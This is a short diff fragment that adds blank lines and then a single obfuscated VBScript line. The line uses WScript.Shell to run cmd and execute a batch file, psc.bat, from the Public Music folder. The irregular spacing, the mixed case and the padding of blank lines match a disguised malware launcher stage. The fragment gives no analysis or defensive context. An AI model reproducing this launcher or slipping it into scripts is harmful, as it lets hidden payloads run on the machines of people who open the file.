@@ -1,0 +1,5 @@
+
+
+
+
+   CreateObject   (   "WScript.Shell"   ).rUn   "cmd /c %Public%\Music\psc.bat & exit"   ,   1
